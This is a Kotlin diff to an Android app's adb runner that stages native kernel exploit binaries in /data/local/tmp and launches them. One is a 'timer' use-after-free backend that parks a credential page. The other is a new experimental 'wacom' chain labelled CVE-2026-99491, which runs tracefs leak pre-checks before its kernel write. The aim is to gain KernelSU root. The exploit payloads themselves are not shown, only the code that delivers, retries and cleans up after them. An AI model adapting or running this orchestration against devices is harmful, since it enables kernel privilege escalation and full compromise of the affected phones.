@@ -4,39 +4,70 @@ import android.content.Context
 import com.timerz9turbo.app.data.ManagerScanner
 import com.timerz9turbo.app.shizuku.TimerTiming
 import com.timerz9turbo.app.shizuku.kernelVersionFromOutput
+import com.timerz9turbo.app.shizuku.nativeArgs
+import com.timerz9turbo.app.shizuku.nativeAssetFor
 import com.timerz9turbo.app.shizuku.timerAssetFor
 
 /**
- * Runs the existing Timer native backend through the local adb shell instead
- * of a Shizuku UserService. The binary orchestration mirrors TimerUserService.
+ * Runs the Timer or the experimental CVE-2026-99491 backend through the local
+ * adb shell instead of a Shizuku UserService. The binary orchestration mirrors
+ * TimerUserService.
  */
 internal class AdbTimerRunner(
     private val context: Context,
     private val client: AdbClient,
 ) {
-    fun run(safeMode: Boolean, managerPackage: String?, onLog: (String) -> Unit): Int {
+    fun run(
+        safeMode: Boolean,
+        managerPackage: String?,
+        experiment99491: Boolean,
+        onLog: (String) -> Unit,
+    ): Int {
         val resolved = ManagerScanner.resolveKsud(context.packageManager, managerPackage)
             ?: throw IllegalStateException("No unambiguous ksud in the selected root manager")
-        val asset = timerAssetFor(System.getProperty("os.version", "").orEmpty())
-        val apkPath = context.applicationInfo.sourceDir
+        val release = System.getProperty("os.version", "").orEmpty()
+        val asset = nativeAssetFor(release, experiment99491)
+        val remote = if (experiment99491) WACOM_REMOTE else TIMER_REMOTE
+        val args = nativeArgs(experiment99491, safeMode)
         val completion = "/data/local/tmp/timerZ9/complete-${System.nanoTime()}.bin"
         val logFile = "/data/local/tmp/timerZ9/timer-adb.log"
         try {
             onLog("<s> ADB shell ready; staging native payload")
             runRemote("mkdir -p /data/local/tmp/timerZ9")
             runRemote("cp ${q(resolved.file.absolutePath)} $KSUD_REMOTE && chmod 755 $KSUD_REMOTE")
-            ensureTimerBinary(onLog)
+            ensurePayload(asset, remote, onLog)
             runRemote("printf '%s\\n' ${q(resolved.packageName)} > $SU_PACKAGE_REMOTE")
             runRemote("printf '%s\\n' $KSUD_REMOTE > $KSUD_PATH_REMOTE")
             onLog("<s> SU manager: ${resolved.packageName}")
             onLog("<s> ksud: $KSUD_REMOTE")
             onLog("[*] safemode ${if (safeMode) "ON" else "OFF"}")
+
+            // The wacom chain's tracefs setup can fail in a process even though
+            // the same binary succeeds in the next one (measured: 20s of retries
+            // inside one process saw no records, the next process found them in
+            // 0.19s).  A fresh process is what changes the outcome, so pre-flight
+            // it with `leak` (calibrate only: no UAF, no kernel write) and only
+            // start the real run once it passes.
+            if (experiment99491) {
+                val attempts = 5
+                for (attempt in 1..attempts) {
+                    onLog("[*] tracefs pre-check $attempt/$attempts")
+                    val probe = client.exec("cd /data/local/tmp && ./wacom leak", timeoutMs = 3_000)
+                    probe.output.lineSequence().filter { it.isNotBlank() }.forEach(onLog)
+                    if (probe.exitCode == 0) break
+                    if (attempt == attempts) {
+                        onLog("[!] tracefs never became ready; not starting the chain")
+                        return 1
+                    }
+                }
+            }
+
             runRemote("rm -f ${q(completion)} ${q(logFile)}; : > ${q(completion)}; : > ${q(logFile)}")
-            onLog("<b> starting timer via ADB: $TIMER_REMOTE fake${if (safeMode) " safemode" else ""}")
+            onLog("<b> starting ${if (experiment99491) "wacom 99491" else "timer"} via ADB: $remote $args")
 
             val script = """
                 cd /data/local/tmp
-                TIMERZ9_COMPLETION_PATH=${q(completion)} setsid $TIMER_REMOTE fake${if (safeMode) " safemode" else ""} >${q(logFile)} 2>&1 </dev/null &
+                TIMERZ9_COMPLETION_PATH=${q(completion)} WACOM99491_COMPLETION_PATH=${q(completion)} setsid $remote $args >${q(logFile)} 2>&1 </dev/null &
                 tail -n +1 -f ${q(logFile)} &
                 TL=${'$'}!
                 i=0
@@ -64,74 +95,89 @@ internal class AdbTimerRunner(
                 }
             }
             if (timedOut) {
-                onLog("[!] Timer did not complete within ${TimerTiming.LOG_WATCH_MS / 1000}s")
+                onLog("[!] ${if (experiment99491) "Wacom 99491" else "Timer"} did not complete within ${TimerTiming.LOG_WATCH_MS / 1000}s")
                 return 1
             }
             if (completionValue != "1") {
-                onLog("[!] Timer completion event: ${completionValue ?: "missing"}")
+                onLog("[!] ${if (experiment99491) "Wacom 99491" else "Timer"} completion event: ${completionValue ?: "missing"}")
                 return 1
             }
             if (!confirmKernel(onLog)) {
-                onLog("[!] KernelSU not confirmed by kernel API (reboot then retry)")
+                onLog(
+                    if (experiment99491) "[!] KernelSU not confirmed by kernel API (wacom run failed; retry when the device is idle)"
+                    else "[!] KernelSU not confirmed by kernel API (reboot then retry)",
+                )
                 return 1
             }
-            onLog("[+] KernelSU confirmed; native credential holder remains parked")
+            onLog(
+                if (experiment99491) "[+] KernelSU confirmed"
+                else "[+] KernelSU confirmed; native credential holder remains parked",
+            )
             return 0
         } finally {
             runCatching {
                 runRemote("rm -f $KSUD_REMOTE $SU_PACKAGE_REMOTE $KSUD_PATH_REMOTE ${q(completion)}")
+                // The payload copy and the work directory are this app's litter,
+                // not the chain's: remove them like the Shizuku path does.
+                runRemote("rm -f $remote")
+                runRemote("rm -rf /data/local/tmp/timerZ9")
             }
         }
     }
 
     fun diagnose(onLog: (String) -> Unit): Int {
         runRemote("mkdir -p /data/local/tmp")
-        ensureTimerBinary()
-        onLog("[*] diagnose: timer ids via ADB (no UAF, safe to retry)")
-        onLog("<s> ${grepSeccomp()}")
-        val result = client.exec("cd /data/local/tmp && ./timer ids", timeoutMs = 30_000)
-        result.output.lineSequence().filter { it.isNotBlank() }.forEach(onLog)
-        if (result.exitCode != 0) onLog("[!] timer ids exit=${result.exitCode}")
-        runCatching {
-            val dmesg = client.exec("dmesg 2>&1 | tail -50", timeoutMs = 10_000)
-            if (dmesg.output.contains("Permission denied") || dmesg.output.isBlank()) {
-                onLog("[*] kernel log not permitted, skipped")
-            } else {
-                dmesg.output.lineSequence().filter { it.isNotBlank() }.toList().takeLast(20)
-                    .forEach { onLog("[k] $it") }
+        val asset = timerAssetFor(System.getProperty("os.version", "").orEmpty())
+        try {
+            ensurePayload(asset, TIMER_REMOTE)
+            onLog("[*] diagnose: timer ids via ADB (no UAF, safe to retry)")
+            onLog("<s> ${grepSeccomp()}")
+            val result = client.exec("cd /data/local/tmp && ./timer ids", timeoutMs = 30_000)
+            result.output.lineSequence().filter { it.isNotBlank() }.forEach(onLog)
+            if (result.exitCode != 0) onLog("[!] timer ids exit=${result.exitCode}")
+            runCatching {
+                val dmesg = client.exec("dmesg 2>&1 | tail -50", timeoutMs = 10_000)
+                if (dmesg.output.contains("Permission denied") || dmesg.output.isBlank()) {
+                    onLog("[*] kernel log not permitted, skipped")
+                } else {
+                    dmesg.output.lineSequence().filter { it.isNotBlank() }.toList().takeLast(20)
+                        .forEach { onLog("[k] $it") }
+                }
             }
+            return result.exitCode
+        } finally {
+            runCatching { runRemote("rm -f $TIMER_REMOTE") }
         }
-        return result.exitCode
     }
 
     /**
-     * Stages the payload matching the running kernel.
+     * Stages the payload matching the running kernel and the selected backend.
      *
      * This must overwrite unconditionally.  A previous run (or an older app
      * version) leaves `/data/local/tmp/timer` behind, and the binary is
      * intentionally detached: it parks while holding a credential page, so it
      * outlives the app process.  Skipping the copy when the file merely exists
      * silently ran the *previous* native build -- the log still looked normal
-     * but none of the new plant-recovery fixes were active.
+     * but none of the new fixes were active.
      */
-    private fun ensureTimerBinary(onLog: (String) -> Unit = {}) {
-        val asset = timerAssetFor(System.getProperty("os.version", "").orEmpty())
+    private fun ensurePayload(asset: String, remote: String, onLog: (String) -> Unit = {}) {
         val cacheDir = context.externalCacheDir ?: context.cacheDir
-        val tempFile = java.io.File(cacheDir, "timer_stage")
+        val tempFile = java.io.File(cacheDir, "payload_stage")
         try {
             context.assets.open(asset).use { input ->
                 tempFile.outputStream().use { output -> input.copyTo(output) }
             }
-            runRemote("cp ${q(tempFile.absolutePath)} $TIMER_REMOTE && chmod 755 $TIMER_REMOTE")
-            onLog("<s> timer staged: $asset -> $TIMER_REMOTE")
+            runRemote("cp ${q(tempFile.absolutePath)} $remote && chmod 755 $remote")
+            onLog("<s> payload staged: $asset -> $remote")
         } finally {
             tempFile.delete()
         }
         // The copy is unconditional, so a silent mismatch means the write
         // failed on the device.  Surface the build tag actually on disk.
         runCatching {
-            val probe = client.exec("$TIMER_REMOTE build", timeoutMs = 10_000)
-            probe.output.lineSequence().filter { it.startsWith("timer ") }
+            val probe = client.exec("$remote build", timeoutMs = 10_000)
+            probe.output.lineSequence()
+                .filter { it.startsWith("timer ") || it.startsWith("wacom ") }
                 .take(2).forEach { onLog("<s> $it") }
         }
     }
@@ -169,6 +215,7 @@ internal class AdbTimerRunner(
 
     private companion object {
         const val TIMER_REMOTE = "/data/local/tmp/timer"
+        const val WACOM_REMOTE = "/data/local/tmp/wacom"
         const val KSUD_REMOTE = "/data/local/tmp/ksud"
         const val SU_PACKAGE_REMOTE = "/data/local/tmp/su_manager_pkg"
         const val KSUD_PATH_REMOTE = "/data/local/tmp/ksud_path"
